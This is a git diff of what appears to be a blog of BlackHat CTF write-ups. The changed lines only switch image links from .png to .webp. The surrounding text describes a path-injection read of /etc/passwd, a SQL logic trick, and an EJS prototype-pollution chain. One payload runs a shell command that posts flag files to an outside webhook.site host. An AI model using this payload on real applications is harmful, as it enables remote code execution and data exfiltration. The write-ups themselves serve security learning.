@@ -289,16 +289,16 @@ To exploit this, we could:
 - The file would be saved safely due to secure_filename(), but the path in the database would contain the malicious path.
 - in a subsequent request to the endpoint `/file/<int:file_id>` which sends us the file based on the `file_path` in the database, it will return the content of the file `/etc/passwd` because the file path in the database is `/etc/passwd` and the file is saved in the server with the name `etc_passwd`
 
-![alt text](<../assets/img/blog/blackhat/watermelone/INJECT.png>)
+![alt text](</assets/img/blog/blackhat/watermelone/INJECT.webp>)
 
 Then get the file id :
-![alt text](<../assets/img/blog/blackhat/watermelone/ID.png>)
+![alt text](</assets/img/blog/blackhat/watermelone/ID.webp>)
 
 Then get the file content:
-![alt text](<../assets/img/blog/blackhat/watermelone/READ.png>)
+![alt text](</assets/img/blog/blackhat/watermelone/READ.webp>)
 
 WE GET THE ADMIN PASSWORD, LETS LOGIN AS ADMIN AND GET THE FLAG
-![alt text](<../assets/img/blog/blackhat/watermelone/FLAG.png>)
+![alt text](</assets/img/blog/blackhat/watermelone/FLAG.webp>)
 
 
 
@@ -693,7 +693,7 @@ To get any note, there are two ways: either by the `note_id` and `note_secret` w
 
 This challenge was particularly mind-boggling, and I spent a considerable amount of time trying to find a way to get the flag. Initially, I couldn't find a way to get the secret, so I decided to investigate the `init.db` file. To my surprise, I discovered that the `id` column is auto-incremented but starts from 66, which means the admin note id is 66 as it's the first note in the database.
 
-![alt text](<../assets/img/blog/blackhat/notey/initdb.png>)
+![alt text](</assets/img/blog/blackhat/notey/initdb.webp>)
 
 This discovery narrowed down my approach to getting the flag by the `note_id` and `note_secret` using the endpoint `/viewNote`. Nevertheless, I still couldn't find a way to get the secret as it's randomly generated.
 
@@ -748,18 +748,18 @@ As a result, the query will select rows where `note_id` is 66 and `0=0`. This co
 
 To further illustrate this concept, here's an example using an online MySQL compiler:
 
-![alt text](<../assets/img/blog/blackhat/notey/online.png>)
+![alt text](</assets/img/blog/blackhat/notey/online.webp>)
 
-![alt text](<../assets/img/blog/blackhat/notey/on2.png>)
+![alt text](</assets/img/blog/blackhat/notey/on2.webp>)
 
 
 This third image illustrates the same concept but this time there are two rows which will make the expression ``` dept = `name` ``` returns 1 so the only row will be returned is the third one.
 
-![alt text](<../assets/img/blog/blackhat/notey/on3.png>)
+![alt text](</assets/img/blog/blackhat/notey/on3.webp>)
 
 To confirm how my exploitation request is interpreted by the database, I also checked my `mysql` logs. Here's the exploitation request:
 
-![alt text](<../assets/img/blog/blackhat/notey/local.png>)
+![alt text](</assets/img/blog/blackhat/notey/local.webp>)
 
 
 ### Getting the flag
@@ -1052,15 +1052,15 @@ then we need to trigger the `render` function from the `ejs` module, we can do t
 
 1 - First we need to register an account with the username `__proto__`, the reason behind that is because the way address is being saved in the `/address` endpoint, it's being saved in the `addresses` object with the username from the session as one the keys, so if we register an account with the username `__proto__` we can pollute the prototype of the `addresses` object.
 
-![alt text](<../assets/img/blog/blackhat/fds/reg.png>)
+![alt text](</assets/img/blog/blackhat/fds/reg.webp>)
 
 2 - Starting of the changing the two properties in interest which are `client` and `escapeFunction`. Polluting client with the value `1`:
 
-![alt text](<../assets/img/blog/blackhat/fds/clients.png>)
+![alt text](</assets/img/blog/blackhat/fds/clients.webp>)
 
 3- Polluting the `escapeFunction` with the value `JSON.stringify; process.mainModule.require('child_process').exec('cat /tmp/flag*.txt | curl -X POST -d @- https://webhook.site/xxxxxxxxx')`:
 
-![alt text](<../assets/img/blog/blackhat/fds/escape.png>)
+![alt text](</assets/img/blog/blackhat/fds/escape.webp>)
 
 4 - visit the `/` endpoint to trigger the `render` function from the `ejs` module
 
@@ -1169,7 +1169,7 @@ else:
 
 #### flag:
 
-![alt text](<../assets/img/blog/blackhat/fds/flag.png>)
+![alt text](</assets/img/blog/blackhat/fds/flag.webp>)
 
 
 
